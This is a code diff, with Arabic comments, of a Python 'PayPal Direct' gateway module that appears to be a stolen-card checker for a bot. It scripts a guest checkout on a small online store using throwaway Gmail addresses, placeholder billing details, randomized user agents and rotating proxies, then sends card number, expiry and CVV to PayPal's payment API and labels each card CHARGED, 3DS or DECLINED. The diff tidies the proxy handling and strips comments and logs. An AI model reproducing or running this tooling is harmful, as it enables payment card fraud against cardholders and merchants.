@@ -1,7 +1,4 @@
-"""paypal_direct.py — بوابة PayPal Direct (alternateuniverseelvis.my-online.store).
-نسخة نظيفة للبوت من الكود الأصلي.
-ترجع dict موحد: {status, card, message, elapsed, proxy, site}
-"""
+"""paypal_direct.py — بوابة PayPal Direct (alternateuniverseelvis)."""
 import asyncio
 import base64
 import random
@@ -44,7 +41,6 @@ def mask(card):
 
 
 def parse_card(raw):
-    """يقبل كل التنسيقات ويرجع dict {cc, mm, yy, cvv} أو None."""
     if not raw:
         return None
     s = str(raw).strip()
@@ -78,8 +74,27 @@ def parse_card(raw):
     return {"cc": cc, "mm": mm, "yy": yy, "cvv": cvv}
 
 
+def _setup_proxies(proxy):
+    """✅ يحوّل البروكسي لصيغة requests الصحيحة."""
+    if not proxy:
+        return None
+    p = str(proxy).strip()
+    if not p:
+        return None
+    if p.startswith(("http://", "https://", "socks5://", "socks4://")):
+        return {"http": p, "https": p}
+    if "@" in p:
+        return {"http": f"http://{p}", "https": f"http://{p}"}
+    if p.count(":") == 3:
+        parts = p.split(":")
+        if len(parts) == 4:
+            ip, port, u, pw = parts
+            purl = f"http://{u}:{pw}@{ip}:{port}"
+            return {"http": purl, "https": purl}
+    return {"http": f"http://{p}", "https": f"http://{p}"}
+
+
 def _get_order_id(response) -> Optional[str]:
-    """يستخرج order_id من رد setupPayPalOrder."""
     try:
         data = response.json()
         if isinstance(data, str):
@@ -104,29 +119,16 @@ class PayPalDirect:
                 timeout=120.0
             )
         except asyncio.TimeoutError:
-            return {
-                "status": "ERROR",
-                "card": mask(cc),
-                "message": "انتهت المهلة (120s)",
-                "price": None,
-                "order": None,
-                "elapsed": 120,
-                "proxy": proxy or "direct",
-                "site": SITE,
-            }
+            return {"status": "ERROR", "card": mask(cc),
+                    "message": "انتهت المهلة", "price": None,
+                    "order": None, "elapsed": 120,
+                    "proxy": proxy or "direct", "site": SITE}
 
     def _sync_check(self, cc, mm, yy, cvv, proxy, log):
         t0 = time.time()
-        result = {
-            "status": "ERROR",
-            "card": mask(cc),
-            "message": "",
-            "price": None,
-            "order": None,
-            "elapsed": 0,
-            "proxy": proxy or "direct",
-            "site": SITE,
-        }
+        result = {"status": "ERROR", "card": mask(cc), "message": "",
+                  "price": None, "order": None, "elapsed": 0,
+                  "proxy": proxy or "direct", "site": SITE}
 
         def _log(msg):
             if log:
@@ -143,47 +145,28 @@ class PayPalDirect:
         ua = _gen_ua()
         s = requests.Session()
         s.verify = False
-        if proxy:
-            if proxy.startswith("http://") or proxy.startswith("https://"):
-                s.proxies = {"http": proxy, "https": proxy}
-            elif proxy.count(":") == 3:
-                ip, port, u, p = proxy.split(":")
-                purl = f"http://{u}:{p}@{ip}:{port}"
-                s.proxies = {"http": purl, "https": purl}
-            else:
-                s.proxies = {"http": f"http://{proxy}", "https": f"http://{proxy}"}
+        # ✅ تصحيح تمرير البروكسي
+        proxies = _setup_proxies(proxy)
+        if proxies:
+            s.proxies.update(proxies)
 
-        s.headers.update({
-            "user-agent": ua,
-            "accept-language": "en-US,en;q=0.9",
-        })
+        s.headers.update({"user-agent": ua, "accept-language": "en-US,en;q=0.9"})
 
         try:
-            # 1) صفحة المنتج
             s.get(f"https://{SITE}/product/spinout", timeout=20, verify=False)
             session_id = s.cookies.get("fwsId")
             if not session_id:
                 result["message"] = "فشل جلب session_id (fwsId)"
                 result["elapsed"] = int(time.time() - t0)
                 return result
-            _log(f"session: {session_id[:20]}...")
 
-            # 2) إضافة للسلة
-            post_headers = {
-                "accept": "application/json, text/javascript, */*; q=0.01",
-                "content-type": "application/json; charset=UTF-8",
-                "origin": f"https://{SITE}",
-                "referer": f"https://{SITE}/product/spinout",
-                "x-requested-with": "XMLHttpRequest",
-            }
-            add_data = {
-                "session": session_id,
-                "storeId": STORE_ID,
-                "qty": 1,
-                "productId": PRODUCT_ID,
-                "variantId": "",
-                "options": [],
-            }
+            post_headers = {"accept": "application/json, text/javascript, */*; q=0.01",
+                            "content-type": "application/json; charset=UTF-8",
+                            "origin": f"https://{SITE}",
+                            "referer": f"https://{SITE}/product/spinout",
+                            "x-requested-with": "XMLHttpRequest"}
+            add_data = {"session": session_id, "storeId": STORE_ID, "qty": 1,
+                        "productId": PRODUCT_ID, "variantId": "", "options": []}
             r2 = s.post(f"https://{SITE}/CartService.svc/AddtoBasketv2",
                         headers=post_headers, json=add_data,
                         timeout=20, verify=False)
@@ -193,23 +176,14 @@ class PayPalDirect:
                 result["elapsed"] = int(time.time() - t0)
                 return result
             cart_id = m.group(1)
-            _log(f"cart: {cart_id[:20]}...")
 
-            # 3) AddCartLog
-            s.get(f"https://{SITE}/CartService.svc/AddCartLog",
-                  timeout=20, verify=False)
+            s.get(f"https://{SITE}/CartService.svc/AddCartLog", timeout=20, verify=False)
             fws_id = s.cookies.get("fwsId") or session_id
 
-            log_data = {
-                "session": fws_id,
-                "cartId": cart_id,
-                "storeId": STORE_ID,
-                "errorlevel": 0,
-                "msg": "GuestCheckout()",
-            }
+            log_data = {"session": fws_id, "cartId": cart_id, "storeId": STORE_ID,
+                        "errorlevel": 0, "msg": "GuestCheckout()"}
             r3 = s.post(f"https://{SITE}/CartService.svc/AddCartLog",
-                        headers=post_headers, json=log_data,
-                        timeout=20, verify=False)
+                        headers=post_headers, json=log_data, timeout=20, verify=False)
             try:
                 storeid = r3.json()["storeId"]
             except (KeyError, ValueError):
@@ -217,87 +191,48 @@ class PayPalDirect:
                 result["elapsed"] = int(time.time() - t0)
                 return result
 
-            # 4) GuestCheckoutV2
             email = f"{''.join(random.choices('abcdefghijklmnop', k=10))}@gmail.com"
-            params = {
-                "shopkeeper": storeid,
-                "sessionid": session_id,
-                "email": email,
-            }
             s.get(f"https://{SITE}/CartService.svc/GuestCheckoutV2",
-                  params=params, timeout=20, verify=False)
+                  params={"shopkeeper": storeid, "sessionid": session_id, "email": email},
+                  timeout=20, verify=False)
 
-            # 5) AddAddress
-            addr_params = {
-                "shopkeeper": storeid,
-                "address_type": "1",
-                "company": "",
-                "forename": "John",
-                "surname": "Smith",
-                "add1": "New york new states 1000",
-                "add2": "",
-                "city": "New york",
-                "county": "New York",
-                "pcode": "10080",
-                "telephone": "012434816444",
-                "mobile": "",
-                "regionid": "75",
-                "countryid": "226",
-                "email": email,
-                "sessionid": session_id,
-                "_": str(int(time.time() * 1000)),
-            }
+            addr_params = {"shopkeeper": storeid, "address_type": "1", "company": "",
+                           "forename": "John", "surname": "Smith",
+                           "add1": "New york new states 1000", "add2": "",
+                           "city": "New york", "county": "New York", "pcode": "10080",
+                           "telephone": "012434816444", "mobile": "",
+                           "regionid": "75", "countryid": "226", "email": email,
+                           "sessionid": session_id, "_": str(int(time.time() * 1000))}
             s.get(f"https://{SITE}/CartService.svc/AddAddress",
                   params=addr_params, timeout=20, verify=False)
 
-            # 6) AddCartLog — PPCPCARD
-            ppcp_data = {
-                "session": session_id,
-                "cartId": cart_id,
-                "storeId": storeid,
-                "errorlevel": 0,
-                "msg": ('PPCPCARD:{"niceType":"Mastercard","type":"master-card",'
-                        '"code":{"name":"CVC","size":3}}'),
-            }
+            ppcp_data = {"session": session_id, "cartId": cart_id, "storeId": storeid,
+                         "errorlevel": 0,
+                         "msg": ('PPCPCARD:{"niceType":"Mastercard","type":"master-card",'
+                                 '"code":{"name":"CVC","size":3}}')}
             s.post(f"https://{SITE}/CartService.svc/AddCartLog",
-                   headers=post_headers, json=ppcp_data,
-                   timeout=20, verify=False)
+                   headers=post_headers, json=ppcp_data, timeout=20, verify=False)
 
-            # 7) setupPayPalOrder
-            order_data = {
-                "request": {
-                    "shopkeeper": STORE_ID,
-                    "cartId": cart_id,
-                    "instructions": "",
-                    "wheredidyouhear": -1,
-                    "ip": "78.161.137.95",
-                    "sessionid": session_id,
-                    "currency": "usd",
-                    "merchant": MERCHANT,
-                    "checkoutSource": "PPCPCARD",
-                },
-            }
+            order_data = {"request": {"shopkeeper": STORE_ID, "cartId": cart_id,
+                                      "instructions": "", "wheredidyouhear": -1,
+                                      "ip": "78.161.137.95", "sessionid": session_id,
+                                      "currency": "usd", "merchant": MERCHANT,
+                                      "checkoutSource": "PPCPCARD"}}
             r_setup = s.post(f"https://{SITE}/CartService.svc/setupPayPalOrder",
-                             headers={
-                                 "accept": "*/*",
-                                 "content-type": "application/json",
-                                 "origin": f"https://{SITE}",
-                                 "referer": f"https://{SITE}/checkout/{session_id}",
-                             },
-                             json=order_data,
-                             timeout=20, verify=False)
+                             headers={"accept": "*/*",
+                                      "content-type": "application/json",
+                                      "origin": f"https://{SITE}",
+                                      "referer": f"https://{SITE}/checkout/{session_id}"},
+                             json=order_data, timeout=20, verify=False)
             order_id = _get_order_id(r_setup)
             if not order_id:
-                result["message"] = "فشل جلب order_id من PayPal setup"
+                result["message"] = "فشل جلب order_id"
                 result["elapsed"] = int(time.time() - t0)
                 return result
-            _log(f"order: {order_id}")
 
-            # 8) صفحة checkout (لجلب access token)
             r_checkout = s.get(f"https://{SITE}/checkout/{session_id}",
                                timeout=20, verify=False)
-            m = re.search(r"data-client-token=['\"]([^'\"]+)['\"]",
-                          r_checkout.text)
+            m = re.search(r"data-client-token=['\"]([^'\"]+)['\"]", r_checkout.text)
             if not m:
                 result["message"] = "فشل جلب client-token"
                 result["elapsed"] = int(time.time() - t0)
@@ -310,40 +245,24 @@ class PayPalDirect:
                 return result
             access_token = tok_m.group(1)
 
-            # 9) PayPal confirm-payment-source (الفحص الفعلي)
-            pp_headers = {
-                "authority": "cors.api.paypal.com",
-                "accept": "*/*",
-                "authorization": f"Bearer {access_token}",
-                "braintree-sdk-version": "3.32.0-payments-sdk-dev",
-                "content-type": "application/json",
-                "origin": "https://assets.braintreegateway.com",
-                "paypal-client-metadata-id": "3d8b036ea47a33910533ec19922137f7",
-                "referer": "https://assets.braintreegateway.com/",
-                "user-agent": ua,
-            }
-            pp_data = {
-                "payment_source": {
-                    "card": {
-                        "number": cc,
-                        "expiry": f"20{yy_short}-{mm}",
-                        "security_code": cvv,
-                        "attributes": {
-                            "verification": {"method": "SCA_ALWAYS"},
-                        },
-                    },
-                },
-                "application_context": {"vault": False},
-            }
+            pp_headers = {"authority": "cors.api.paypal.com", "accept": "*/*",
+                          "authorization": f"Bearer {access_token}",
+                          "braintree-sdk-version": "3.32.0-payments-sdk-dev",
+                          "content-type": "application/json",
+                          "origin": "https://assets.braintreegateway.com",
+                          "paypal-client-metadata-id": "3d8b036ea47a33910533ec19922137f7",
+                          "referer": "https://assets.braintreegateway.com/",
+                          "user-agent": ua}
+            pp_data = {"payment_source": {"card": {"number": cc,
+                                                   "expiry": f"20{yy_short}-{mm}",
+                                                   "security_code": cvv,
+                                                   "attributes": {"verification": {"method": "SCA_ALWAYS"}}}},
+                       "application_context": {"vault": False}}
             r_final = s.post(
                 f"https://cors.api.paypal.com/v2/checkout/orders/{order_id}/confirm-payment-source",
-                headers=pp_headers, json=pp_data,
-                timeout=30, verify=False)
+                headers=pp_headers, json=pp_data, timeout=30, verify=False)
 
             text = r_final.text or ""
-            _log(f"paypal: {text[:300]}")
-
-            # 10) تصنيف النتيجة
             try:
                 data = r_final.json()
             except Exception:
@@ -351,32 +270,28 @@ class PayPalDirect:
 
             status_field = (data.get("status") or "").upper()
 
-            if status_field in ("COMPLETED", "APPROVED") or '"status":"COMPLETED"' in text:
+            if status_field in ("COMPLETED", "APPROVED"):
                 result["status"] = "CHARGED"
                 result["message"] = "COMPLETED"
                 result["order"] = order_id
                 result["elapsed"] = int(time.time() - t0)
                 return result
-
             if "PAYER_ACTION_REQUIRED" in text or "requires_action" in text.lower():
                 result["status"] = "3DS"
                 result["message"] = "PAYER_ACTION_REQUIRED"
                 result["elapsed"] = int(time.time() - t0)
                 return result
-
             if "INSTRUMENT_DECLINED" in text:
                 result["status"] = "DECLINED"
                 result["message"] = "INSTRUMENT_DECLINED"
                 result["elapsed"] = int(time.time() - t0)
                 return result
-
             if "INSUFFICIENT_FUNDS" in text:
                 result["status"] = "DECLINED"
                 result["message"] = "INSUFFICIENT_FUNDS"
                 result["elapsed"] = int(time.time() - t0)
                 return result
 
-            # استخراج رسالة الخطأ
             try:
                 details = data.get("details") or []
                 if details:
